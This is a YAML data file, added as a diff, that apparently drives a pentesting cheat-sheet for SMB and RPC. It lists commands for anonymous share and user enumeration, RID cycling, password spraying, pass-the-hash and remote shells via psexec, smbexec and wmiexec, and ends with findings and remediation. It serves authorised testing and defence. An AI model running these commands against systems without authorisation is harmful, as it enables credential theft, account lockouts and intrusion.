@@ -1,0 +1,513 @@
+id: smb
+name: SMB + RPC
+button: SMB
+ports:
+  - { port: 445, proto: tcp, default: true, note: SMB directly over TCP }
+  - { port: 139, proto: tcp, note: SMB over NetBIOS }
+aliases: [cifs, samba, netbios, netbios-ssn, microsoft-ds, rpc, msrpc]
+category: file
+os: [windows, linux]
+tags: [anon, user-enum, download, upload, rce]
+summary: >
+  Windows file sharing (Samba on Linux). A null session can hand you shares,
+  users and the password policy without credentials.
+
+about: |
+  SMB (Server Message Block) is Windows' protocol for sharing files, printers and
+  named pipes. **Samba** is the Unix implementation, so you will meet SMB on Linux
+  boxes too. File servers, domain controllers and most workstations expose it.
+
+  For a tester it is one of the richest ports there is. Without credentials, a
+  *null session* or the *guest* account may list shares, read files and, through
+  RPC over the `IPC$` share, enumerate users, groups and the password policy. With
+  credentials, SMB tells you where they work; with admin rights it runs commands.
+
+how_it_works: |
+  | Port | What runs there |
+  |---|---|
+  | **445/tcp** | SMB directly over TCP: the modern default |
+  | **139/tcp** | SMB over the NetBIOS session service (older systems, Samba) |
+  | 137/udp, 138/udp | NetBIOS name and datagram services |
+
+  **Versions that matter**
+
+  | Dialect | Seen on | Why you care |
+  |---|---|---|
+  | SMBv1 (CIFS) | XP / 2003, old Samba, or left enabled by mistake | Weak and old; the MS17-010 family. Report it |
+  | SMB 2.x | Vista / 2008 onwards | Normal |
+  | SMB 3.x | Windows 8 / 2012 onwards | Adds encryption |
+
+  **Signing.** SMB signing protects each message against tampering. When a host
+  says *signing not required*, NTLM authentication to it can be relayed. Domain
+  controllers require signing by default; workstations and member servers often
+  don't.
+
+  **Null vs guest.** A *null session* logs in with an empty user and an empty
+  password. *Guest* logs in as the built-in guest account, which Samba often hands
+  to any unknown user (`map to guest = bad user`). They are allowed separately, so
+  try both.
+
+  **RPC over SMB.** The hidden `IPC$` share carries MS-RPC named pipes (`\samr`,
+  `\lsarpc`, `\srvsvc`). That is how `rpcclient`, `enum4linux-ng` and Impacket ask
+  for users and policies: if you can open `IPC$`, you can usually ask questions.
+
+auth_modes: [anon, creds, hash]
+
+steps:
+  - id: scan
+    title: Scan it
+    why: Version, OS, SMB dialects and the signing setting in one pass.
+    details: |
+      The default scripts (`-sC`) include `smb2-security-mode`, `smb2-time` and, on
+      SMBv1 hosts, `smb-os-discovery`. Samba prints its version in the version
+      column: look it up with `searchsploit`. `nxc` gives the same overview in a
+      single line, including the hostname and the domain, and works on a range.
+    tags: [scan, banner]
+    tools:
+      - tool: nmap
+        commands:
+          - cmd: "sudo nmap -sV -sC -p {{#defaultport}}139,445{{/defaultport}}{{^defaultport}}{{port}}{{/defaultport}} {{target}}{{#outdir}} -oA {{outdir}}/smb{{/outdir}}"
+          - cmd: "sudo nmap -p {{port}} --script smb-protocols,smb2-security-mode {{target}}"
+            note: which dialects are offered (SMBv1?) and whether signing is required
+      - tool: nxc
+        commands:
+          - cmd: "{{tool.nxc}} smb {{target}}{{^defaultport}} --port {{port}}{{/defaultport}}"
+            cidr: true
+            note: one line per host, also for a whole range
+      - tool: msfconsole
+        commands:
+          - cmd: "msfconsole -q -x 'use auxiliary/scanner/smb/smb_version; set RHOSTS {{target}}; run; exit'"
+            oscp: Metasploit module; counts toward the one-machine limit
+    output: |
+      SMB  10.10.10.5  445  FILES01  [*] Windows Server 2019 Build 17763 x64 (name:FILES01) (domain:example.lab) (signing:False) (SMBv1:False)
+                                                                                        ← relayable (report it)
+    read_output:
+      - "`name:` and `domain:` = hostname and domain: add both to `/etc/hosts` and fill in the Domain field"
+      - "`signing:False` = signing not required, so NTLM relay works against this host (report it)"
+      - "`SMBv1:True` = the legacy dialect is enabled (report it; MS17-010 family)"
+      - "Samba in nmap's version column → `searchsploit samba <version>`"
+    next:
+      - text: "Signing off or SMBv1 on are findings by themselves → see *Report it* below"
+
+  - id: list-shares
+    title: List the shares (null, then guest)
+    why: Anonymous first. Tools disagree about access, so confirm by hand.
+    details: |
+      Shares ending in `$` (`C$`, `ADMIN$`) are hidden admin shares and need admin
+      rights. `IPC$` and `print$` are defaults and rarely hold files: **custom
+      shares** are the interesting ones. A null session that is refused does not
+      mean guest is refused too.
+    tags: [anon, download]
+    when: [anon]
+    tools:
+      - tool: smbclient
+        commands:
+          - cmd: "smbclient -N -L //{{target}}{{^defaultport}} -p {{port}}{{/defaultport}}"
+            note: "-N = no password (null session), -L = list shares"
+      - tool: nxc
+        commands:
+          - cmd: "{{tool.nxc}} smb {{target}} -u '' -p '' --shares"
+            note: null session, with your READ/WRITE per share
+          - cmd: "{{tool.nxc}} smb {{target}} -u 'guest' -p '' --shares"
+            note: guest often works when null doesn't
+      - tool: smbmap
+        commands:
+          - cmd: "smbmap -H {{target}}{{^defaultport}} -P {{port}}{{/defaultport}}"
+            note: null session
+          - cmd: "smbmap -H {{target}} -u guest -p ''"
+            note: guest
+    output: |
+      	Sharename       Type      Comment
+      	---------       ----      -------
+      	print$          Disk      Printer Drivers
+      	notes           Disk      Team notes              ← custom share = interesting
+      	IPC$            IPC       IPC Service (Samba 4.15.13-Ubuntu)
+      SMB1 disabled -- no workgroup available
+    read_output:
+      - "A share listed is not a share you can read: check the permission column in `nxc` / `smbmap`, then connect"
+      - "`READ,WRITE` in nxc = you can upload → foothold candidate if it is a web root or a scripts folder"
+      - "`IPC$` listed = RPC is reachable → the RPC step below"
+      - "The comment column leaks versions (`Samba 4.15.13`) and purpose (`backups`, `IT`)"
+    warnings:
+      - type: info
+        text: smbmap may say `NO ACCESS` while nxc says `READ,WRITE` for the same share. Never cross a share off based on one tool.
+    next:
+      - text: "Readable share → connect and download"
+        step: smb#connect
+
+  - id: list-shares-auth
+    title: List the shares with your credentials
+    why: A valid account usually sees more shares, and your permission on each.
+    tags: [login, download]
+    when: [creds, hash]
+    tools:
+      - tool: nxc
+        commands:
+          - cmd: "{{tool.nxc}} smb {{target}} {{> nxc_creds}}{{#domain}} -d {{domain}}{{/domain}} --shares"
+            note: "add --local-auth for a local (non-domain) account"
+      - tool: smbclient
+        commands:
+          - cmd: "smbclient -L //{{target}} {{> smbclient_creds}}{{#domain}} -W {{domain}}{{/domain}}"
+      - tool: smbmap
+        commands:
+          - cmd: "smbmap -H {{target}} -u {{user}} {{#hash}}-p aad3b435b51404eeaad3b435b51404ee:{{hash}}{{/hash}}{{^hash}}-p {{pass}}{{/hash}}{{#domain}} -d {{domain}}{{/domain}}"
+            note: smbmap takes a hash as LM:NT in -p
+    output: |
+      SMB  10.10.10.5  445  FILES01  [+] example.lab\alice:Winter2026!
+      SMB  10.10.10.5  445  FILES01  Share           Permissions     Remark
+      SMB  10.10.10.5  445  FILES01  -----           -----------     ------
+      SMB  10.10.10.5  445  FILES01  ADMIN$                          Remote Admin
+      SMB  10.10.10.5  445  FILES01  C$                              Default share
+      SMB  10.10.10.5  445  FILES01  IT              READ,WRITE      ← write = upload
+      SMB  10.10.10.5  445  FILES01  IPC$            READ            Remote IPC
+    read_output:
+      - "`[+]` = the credentials are valid; `(Pwn3d!)` after it = local admin → the shell step"
+      - "`READ` on `ADMIN$` / `C$` also means admin"
+    next:
+      - text: "Readable share → connect and download"
+        step: smb#connect
+
+  - id: connect
+    title: Connect, browse and download
+    why: Open a readable share, look around, pull everything down and test whether you can write.
+    details: |
+      `smbclient` gives an FTP-like prompt (`smb: \>`). For a big share, switch
+      `recurse` on and `prompt` off, then `mget *` downloads everything into your
+      current directory. Upload a harmless file with `put` to test write access,
+      and delete it again.
+
+      `spider_plus` maps every readable file on every share into a JSON index, and
+      with `DOWNLOAD_FLAG=True` downloads them too: good for a quick sweep.
+    tags: [anon, login, download, upload]
+    tools:
+      - tool: smbclient
+        commands:
+          - cmd: "smbclient {{#anon}}-N{{/anon}}{{^anon}}{{> smbclient_creds}}{{#domain}} -W {{domain}}{{/domain}}{{/anon}} //{{target}}/{{?share}}"
+            note: "null session; for guest use -U 'guest%' instead of -N"
+          - cmd: |-
+              ls
+              cd {{?dir}}
+              get {{?file}}
+              recurse ON
+              prompt OFF
+              mget *
+              put test.txt
+              !cat {{?file}}
+            interactive: true
+            prompt: 'smb: \>'
+            note: "! runs a command on your own machine"
+      - tool: smbmap
+        commands:
+          - cmd: "smbmap -H {{target}} {{#anon}}-u '' -p ''{{/anon}}{{^anon}}-u {{user}} {{#hash}}-p aad3b435b51404eeaad3b435b51404ee:{{hash}}{{/hash}}{{^hash}}-p {{pass}}{{/hash}}{{/anon}} -r {{?share}}"
+            note: list a share recursively
+          - cmd: "smbmap -H {{target}} {{#anon}}-u '' -p ''{{/anon}}{{^anon}}-u {{user}} {{#hash}}-p aad3b435b51404eeaad3b435b51404ee:{{hash}}{{/hash}}{{^hash}}-p {{pass}}{{/hash}}{{/anon}} --download {{?share}}/{{?file}}"
+            note: download one file
+      - tool: nxc
+        commands:
+          - cmd: "{{tool.nxc}} smb {{target}} {{#anon}}-u '' -p ''{{/anon}}{{^anon}}{{> nxc_creds}}{{/anon}} -M spider_plus -o DOWNLOAD_FLAG=True"
+            note: index (and download) every readable file; the output folder is printed at the end
+    output: |
+      smb: \> ls
+        .                                   D        0  Wed Mar  4 10:12:01 2026
+        ..                                  D        0  Wed Mar  4 10:11:47 2026
+        deploy-notes.txt                    N     3087  Wed Mar  4 10:12:01 2026   ← read every text file
+        backup.zip                          N   410332  Tue Mar  3 18:40:12 2026
+      		9183416 blocks of size 1024. 4120560 blocks available
+    read_output:
+      - "`D` = directory, `N` = normal file; the number is the size in bytes"
+      - "`NT_STATUS_ACCESS_DENIED` on `ls` = you can connect but not list: try `get` on a known file name anyway"
+      - "Look for scripts, configs, backups and notes: passwords hide in them"
+    warnings:
+      - type: noisy
+        text: "`mget *` with recurse on a large share downloads everything. Check the size first."
+    next:
+      - text: "Found a password in a file → switch Auth to *User + password* and try it everywhere"
+        step: smb#where-else
+
+  - id: rpc
+    title: Ask RPC for users, groups and the domain
+    why: Over IPC$, a null session often still answers user and group queries.
+    details: |
+      `enumdomusers` gives names and RIDs. If it is refused, querying RIDs one by
+      one (RID cycling) often still works: 500 is the built-in Administrator, 501
+      Guest, and real accounts start at 1000. `lookupsid` and `nxc --rid-brute`
+      automate that.
+
+      Put every name you find into `users.txt`: it feeds the spraying step and
+      every other service.
+    tags: [anon, user-enum]
+    when: [anon, creds, hash]
+    tools:
+      - tool: rpcclient
+        commands:
+          - cmd: "rpcclient {{#anon}}-U '' -N{{/anon}}{{^anon}}{{> smbclient_creds}}{{/anon}} {{target}}"
+            note: opens the rpcclient $> prompt
+          - cmd: |-
+              srvinfo
+              enumdomains
+              querydominfo
+              netshareenumall
+              netsharegetinfo {{?share}}
+              enumdomusers
+              queryuser 0x3e9
+              enumdomgroups
+              querygroupmem 0x200
+              getdompwinfo
+            interactive: true
+            prompt: 'rpcclient $>'
+          - cmd: "rpcclient {{#anon}}-U '' -N{{/anon}}{{^anon}}{{> smbclient_creds}}{{/anon}} {{target}} -c enumdomusers | awk -F'[][]' '{print $2}' > users.txt"
+            note: usernames straight into users.txt
+          - cmd: |-
+              for i in {500..1100}; do rpcclient -N -U '' {{target}} -c "queryuser 0x$(printf '%x' "$i")" | grep -E 'User Name|user_rid|group_rid' && echo; done
+            note: RID cycling by hand, when enumdomusers is denied
+      - tool: impacket
+        commands:
+          - cmd: "{{tool.impacket.samrdump}} {{#anon}}{{target}}{{/anon}}{{^anon}}{{> impacket_target}}{{/anon}}"
+            note: users with their details through SAMR
+          - cmd: "{{tool.impacket.lookupsid}} {{#anon}}guest@{{target}} -no-pass{{/anon}}{{^anon}}{{> impacket_target}}{{/anon}}"
+            note: RID cycling through LSARPC
+      - tool: nxc
+        commands:
+          - cmd: "{{tool.nxc}} smb {{target}} {{#anon}}-u '' -p ''{{/anon}}{{^anon}}{{> nxc_creds}}{{/anon}} --users"
+          - cmd: "{{tool.nxc}} smb {{target}} {{#anon}}-u 'guest' -p ''{{/anon}}{{^anon}}{{> nxc_creds}}{{/anon}} --rid-brute"
+            note: RID cycling; works more often than --users
+          - cmd: "{{tool.nxc}} smb {{target}} {{#anon}}-u '' -p ''{{/anon}}{{^anon}}{{> nxc_creds}}{{/anon}} --groups"
+      - tool: enum4linux-ng
+        commands:
+          - cmd: "enum4linux-ng -A {{target}}{{^anon}} -u {{user}} -p {{pass}}{{/anon}}{{#outdir}} -oA {{outdir}}/enum4linux{{/outdir}}"
+            note: "everything at once: shares, users, groups, policy, OS. Takes a password, not a hash"
+    output: |
+      rpcclient $> enumdomusers
+      user:[Administrator] rid:[0x1f4]          ← 0x1f4 = 500, the built-in admin
+      user:[Guest] rid:[0x1f5]
+      user:[alice] rid:[0x3e9]                  ← 0x3e9 = 1001, a real account
+      user:[svc_backup] rid:[0x3ea]             ← service accounts: weak passwords, old
+    read_output:
+      - "RIDs are hex: `0x1f4` = 500 (Administrator), `0x1f5` = 501 (Guest), `0x3e8`+ = 1000+ (created accounts)"
+      - "`queryuser` shows the description field: admins write passwords there"
+      - "`result was NT_STATUS_ACCESS_DENIED` = this query is locked down: try RID cycling instead"
+    next:
+      - text: "You have users.txt → check the password policy, then spray"
+        step: smb#passpol
+
+  - id: passpol
+    title: Read the password policy before you spray
+    why: The lockout threshold tells you how many guesses per account you can afford.
+    tags: [anon, user-enum, brute]
+    tools:
+      - tool: nxc
+        commands:
+          - cmd: "{{tool.nxc}} smb {{target}} {{#anon}}-u '' -p ''{{/anon}}{{^anon}}{{> nxc_creds}}{{/anon}} --pass-pol"
+      - tool: rpcclient
+        commands:
+          - cmd: "rpcclient {{#anon}}-U '' -N{{/anon}}{{^anon}}{{> smbclient_creds}}{{/anon}} {{target}} -c getdompwinfo"
+      - tool: enum4linux-ng
+        commands:
+          - cmd: "enum4linux-ng -P {{target}}{{^anon}} -u {{user}} -p {{pass}}{{/anon}}"
+    output: |
+      Minimum password length: 7
+      Password history length: 24
+      Maximum password age: 41 days 23 hours 52 minutes
+      Password Complexity Flags: 000001
+      Account Lockout Threshold: 5               ← stay below this per window
+      Locked Account Duration: 30 minutes
+      Reset Account Lockout Counter: 30 minutes
+    read_output:
+      - "`Account Lockout Threshold: None` = no lockout at all"
+      - "Threshold 5, reset 30 minutes = at most 3–4 guesses per account every 30 minutes"
+      - "Minimum length and complexity shape your wordlist: `Season+Year!` patterns fit most policies"
+
+  - id: spray
+    title: Spray or brute-force credentials
+    why: With users.txt and a small password list, test logins without locking accounts.
+    details: |
+      Spray one password across all users, wait out the lockout window, then the
+      next one. Switch the User and Pass fields to *list* to get the list flags.
+    tags: [brute]
+    when: [anon]
+    tools:
+      - tool: nxc
+        commands:
+          - cmd: "{{tool.nxc}} smb {{target}} {{> nxc_creds}}{{#domain}} -d {{domain}}{{/domain}} --continue-on-success"
+            cidr: true
+            note: "--continue-on-success keeps going after the first hit"
+      - tool: hydra
+        commands:
+          - cmd: "hydra {{> hydra_creds}} -t 1 smb://{{target}}"
+            note: hydra's smb module only speaks SMBv1; prefer nxc on modern hosts
+      - tool: msfconsole
+        commands:
+          - cmd: "msfconsole -q -x 'use auxiliary/scanner/smb/smb_login; set RHOSTS {{target}}; set USER_FILE users.txt; set PASS_FILE passwords.txt; run; exit'"
+            oscp: Metasploit module; counts toward the one-machine limit
+    output: |
+      SMB  10.10.10.5  445  FILES01  [-] example.lab\bob:Winter2026! STATUS_LOGON_FAILURE
+      SMB  10.10.10.5  445  FILES01  [+] example.lab\alice:Winter2026!            ← valid
+      SMB  10.10.10.5  445  FILES01  [+] example.lab\svc_backup:Winter2026! (Pwn3d!)   ← local admin
+    read_output:
+      - "`[+]` = valid credentials; `(Pwn3d!)` = local administrator on that host"
+      - "`STATUS_ACCOUNT_LOCKED_OUT` = stop immediately"
+      - "`STATUS_PASSWORD_MUST_CHANGE` = the password is right but expired: still a finding"
+    warnings:
+      - type: lockout
+        text: Check the password policy first. Spraying past the lockout threshold locks real users out.
+
+  - id: where-else
+    title: Where else do the credentials work?
+    why: People reuse passwords and accounts span services. Test the credential everywhere you can reach.
+    tags: [login, brute]
+    when: [creds, hash]
+    tools:
+      - tool: nxc
+        commands:
+          - cmd: "{{tool.nxc}} smb {{target}} {{> nxc_creds}}{{#domain}} -d {{domain}}{{/domain}} --continue-on-success"
+            cidr: true
+            note: put a range in the target field to test the whole subnet
+          - cmd: "{{tool.nxc}} winrm {{target}} {{> nxc_creds}}"
+            cidr: true
+          - cmd: "{{tool.nxc}} rdp {{target}} {{> nxc_creds}}"
+            cidr: true
+          - cmd: "{{tool.nxc}} mssql {{target}} {{> nxc_creds}}"
+            cidr: true
+          - cmd: "{{tool.nxc}} smb {{target}} {{> nxc_creds}} --local-auth"
+            cidr: true
+            note: the same name and password as a local account
+    read_output:
+      - "`(Pwn3d!)` on smb or winrm = you can run commands there"
+      - "Valid on rdp without `(Pwn3d!)` may still mean a desktop login"
+
+  - id: shell
+    title: "Admin? Get a shell"
+    why: Local admin over SMB (Pwn3d!) means you can run commands remotely.
+    details: |
+      `psexec` uploads a service binary to `ADMIN$` and starts it (SYSTEM, loud).
+      `smbexec` and `wmiexec` leave less behind; `wmiexec` runs as your user. Try
+      the quieter ones first.
+    tags: [login]
+    when: [creds, hash]
+    tools:
+      - tool: impacket
+        commands:
+          - cmd: "{{tool.impacket.wmiexec}} {{> impacket_target}}"
+            note: semi-interactive shell as your user, over WMI + SMB
+          - cmd: "{{tool.impacket.smbexec}} {{> impacket_target}}"
+          - cmd: "{{tool.impacket.psexec}} {{> impacket_target}}"
+            note: SYSTEM shell; writes a binary and creates a service
+      - tool: nxc
+        commands:
+          - cmd: "{{tool.nxc}} smb {{target}} {{> nxc_creds}} -x whoami"
+            note: one command through cmd.exe; -X for PowerShell
+    warnings:
+      - type: noisy
+        text: "psexec writes a binary and creates a service: antivirus and event logs notice. Prefer wmiexec or smbexec."
+
+reference:
+  - title: "smb: \\> commands"
+    columns: [Command, Does]
+    rows:
+      - ["`ls` / `dir`", "List the current directory"]
+      - ["`cd <dir>`", "Change directory (`cd ..` goes up)"]
+      - ["`get <file>`", "Download one file"]
+      - ["`mget <mask>`", "Download several files (`mget *`)"]
+      - ["`recurse ON`", "Make `ls` / `mget` go into subdirectories"]
+      - ["`prompt OFF`", "Don't ask for confirmation per file"]
+      - ["`put <file>`", "Upload a file (tests write access)"]
+      - ["`allinfo <file>`", "Timestamps and alternate data streams"]
+      - ["`!<cmd>`", "Run a command on your own machine"]
+      - ["`exit`", "Leave"]
+  - title: "rpcclient $> queries"
+    columns: [Query, Returns]
+    rows:
+      - ["`srvinfo`", "Server OS version and type"]
+      - ["`enumdomains`", "Domains on the server"]
+      - ["`querydominfo`", "Domain, server role, user count"]
+      - ["`netshareenumall`", "All shares, hidden ones included"]
+      - ["`netsharegetinfo <share>`", "Path and ACL of one share"]
+      - ["`enumdomusers`", "Usernames + RIDs"]
+      - ["`queryuser <rid>`", "One user's details, including the description"]
+      - ["`enumdomgroups`", "Groups + RIDs"]
+      - ["`querygroupmem <rid>`", "Members of a group (`0x200` = Domain Admins)"]
+      - ["`getdompwinfo`", "Minimum password length and complexity"]
+      - ["`lookupnames <name>`", "SID of a user or group"]
+  - title: Well-known RIDs
+    columns: [RID, Hex, Account]
+    rows:
+      - ["500", "0x1f4", "Administrator"]
+      - ["501", "0x1f5", "Guest"]
+      - ["502", "0x1f6", "krbtgt (domain controllers)"]
+      - ["512", "0x200", "Domain Admins (group)"]
+      - ["513", "0x201", "Domain Users (group)"]
+      - ["1000+", "0x3e8+", "Accounts created by people"]
+
+troubleshooting:
+  - symptom: "`NT_STATUS_ACCESS_DENIED` on a null session"
+    cause: Null sessions are disabled
+    fix: "Try guest (`-U 'guest%'`, `-u 'guest' -p ''`), then credentials"
+  - symptom: "`NT_STATUS_LOGON_FAILURE`"
+    cause: Wrong password, unknown user, or the wrong domain
+    fix: "Check the domain (`-W` / `-d`); for a local account use `--local-auth` (nxc) or `-W .`"
+  - symptom: "`protocol negotiation failed: NT_STATUS_CONNECTION_DISCONNECTED`"
+    cause: The server only speaks SMBv1, which your client disables
+    fix: "`smbclient --option='client min protocol=NT1' …`; it is also a finding"
+  - symptom: "`NT_STATUS_IO_TIMEOUT` or connection refused"
+    cause: Port filtered, or only 139 is open
+    fix: "Re-check the port; try `-p 139` (smbclient) / `--port 139` (nxc)"
+  - symptom: "`tree connect failed: NT_STATUS_BAD_NETWORK_NAME`"
+    cause: Share name typo, or a share with spaces not quoted
+    fix: "Copy the exact name from the listing; quote it: `'//10.10.10.5/My Share'`"
+  - symptom: smbmap says `NO ACCESS`, nxc says `READ`
+    cause: The tools test access differently
+    fix: Connect with smbclient and run `ls` to be sure
+  - symptom: "`STATUS_PASSWORD_MUST_CHANGE`"
+    cause: Valid password that has expired
+    fix: "Change it with `smbpasswd -r <target> -U <user>` if in scope, and report it"
+
+config_review:
+  file: /etc/samba/smb.conf
+  read: "grep -v '^[[:space:]]*[#;]' /etc/samba/smb.conf | grep -v '^[[:space:]]*$'"
+  intro: |
+    On a compromised Linux host, read the Samba config to see why a share is open
+    and whether another share is more interesting than the ones you could list.
+  rows:
+    - setting: "browseable = yes"
+      why: The share shows up in listings for everyone
+    - setting: "read only = no / writable = yes"
+      why: Users can create and change files
+    - setting: "guest ok = yes"
+      why: Anyone can connect without a password
+    - setting: "map to guest = bad user"
+      why: Unknown usernames silently become guest
+    - setting: "enable privileges = yes"
+      why: Honours privileges assigned to SIDs
+    - setting: "create mask = 0777 / directory mask = 0777"
+      why: New files and folders are world-writable
+    - setting: "logon script = script.sh"
+      why: Runs at user login; a writable script = code execution for whoever logs in
+    - setting: "magic script = script.sh"
+      why: Samba executes a file with this name after it is closed on the share; writable share = RCE
+    - setting: "magic output = script.out"
+      why: Where the output of the magic script goes
+
+report:
+  findings:
+    - SMB signing not required (NTLM relay)
+    - SMBv1 enabled
+    - Null session allowed (shares, users, password policy)
+    - Guest access to shares
+    - Sensitive files readable on shares
+    - Writable shares
+    - No or weak account lockout policy
+  remediation: |
+    Require SMB signing on all hosts, disable SMBv1, and disable null and guest
+    sessions (`RestrictAnonymous`, `map to guest = never`). Review share and file
+    permissions so that only the people who need a share can read or write it, move
+    secrets out of shares, and enforce an account lockout policy.
+
+see_also: [ftp, nfs, rsync, winrm, ldap]
+sources:
+  - { title: "HackTricks: Pentesting SMB", url: "https://book.hacktricks.wiki/en/network-services-pentesting/pentesting-smb/index.html" }
+  - { title: "Samba smb.conf manual", url: "https://www.samba.org/samba/docs/current/man-html/smb.conf.5.html" }
+  - { title: "NetExec wiki", url: "https://www.netexec.wiki/" }
+
+seo:
+  title: "SMB Enumeration (Port 139, 445): smbclient, nxc, enum4linux-ng"
+  description: "SMB enumeration commands for port 445: null sessions, list shares with smbclient and nxc, rpcclient, enum4linux-ng, RID brute force and pass-the-hash."
